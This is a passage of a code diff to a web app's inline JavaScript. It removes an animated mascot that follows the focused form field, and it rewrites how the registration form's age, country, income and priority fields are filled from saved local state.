-        const slot = document.getElementById("fieldTrackerSlot");
-        const mascot = document.getElementById("devilMascot");
-        const shell = document.getElementById("appShell");
-        if (!el || !slot || !mascot || !shell) return;
-        const shellRect = shell.getBoundingClientRect();
-        const rect = el.getBoundingClientRect();
-        if (!rect.width || !rect.height) return;
-        slot.appendChild(mascot);
-        slot.classList.add("active-tracker");
-        const x = Math.max(8, Math.min(rect.right - shellRect.left - 58, shell.clientWidth - 62));
-        const y = Math.max(4, Math.min(rect.top - shellRect.top - 46, shell.clientHeight - 52));
-        slot.style.transform = `translate3d(${Math.round(x)}px, ${Math.round(y)}px, 0)`;
+        } catch (_) {}
     }
 
     window.addEventListener("DOMContentLoaded", () => {
-        const ageSelect = document.getElementById("regAge");
+        const ageSel = document.getElementById("regAge");
         for (let i = 18; i <= 100; i++) {
-            const opt = document.createElement("option");
-            opt.value = i;
-            opt.textContent = i;
-            ageSelect.appendChild(opt);
+            const o = document.createElement("option");
+            o.value = i; o.textContent = i; ageSel.appendChild(o);
         }
-
-        const countrySelect = document.getElementById("regCountry");
+        const cSel = document.getElementById("regCountry");
         COUNTRIES_DATA.forEach(c => {
-            const opt = document.createElement("option");
-            opt.value = c.name;
-            opt.textContent = c.name;
-            countrySelect.appendChild(opt);
+            const o = document.createElement("option");
+            o.value = c.name; o.textContent = c.name; cSel.appendChild(o);
         });
 
-        const profile = getProfileData();
-        if (profile.name) document.getElementById("regName").value = profile.name;
-        if (profile.age) document.getElementById("regAge").value = profile.age;
-        if (profile.gender) selectGender(profile.gender);
-        if (profile.country) {
-            countrySelect.value = profile.country;
-            handleCountryChange();
+        loadState();
+        cSel.value = state.country || "United States";
+        if (state.name) document.getElementById("regName").value = state.name;
+        if (state.age) ageSel.value = state.age;
+        if (state.gender) selectGender(state.gender);
+        if (state.occupation) document.getElementById("regOccupation").value = state.occupation;
+        if (state.monthlyIncome) document.getElementById("regIncome").value = state.monthlyIncome;
+        document.querySelectorAll("#priorityOptions .multi-option-btn").forEach(btn => {
+            if (state.priorities.includes(btn.dataset.value)) btn.classList.add("selected");
+        });
+        updateCurrencyBadges();
+
+        if (state.registered) {
+            showScreen("screenDashboard");
+        } else {
+            showScreen("screenRegistration");
         }
-        if (profile.occupation) document.getElementById("regOccupation").value = profile.occupation;
-        if (profile.income) document.getElementById("regIncome").value = profile.income;
-
-        try {
-            selectedPriorities = JSON.parse(localStorage.getItem(STORAGE_PRIORITIES_KEY) || "[]");
-            document.querySelectorAll("#priorityOptions .multi-option-btn").forEach(btn => {
-                if (selectedPriorities.includes(btn.dataset.value)) btn.classList.add("selected");
-            });
-        } catch (_) {
-            selectedPriorities = [];
-        }
-
-        document.getElementById("appShell").addEventListener("pointerdown", (e) => {
-            const target = e.target.closest("input, select, .gender-btn, .multi-option-btn");
-            if (target) moveTrackerAboveElement(target);
-        }, true);
-
-        poseInterval = setInterval(() => {
-            currentPose = (currentPose + 1) % 4;
-            const m = document.getElementById("devilMascot");
-            if (m) m.setAttribute("data-pose", String(currentPose));
-        }, 1600);
-
-        const savedStep = localStorage.getItem(STORAGE_STEP_KEY) || "registration";
-        setScreenStep(savedStep);
     });
 </script>
 </body>
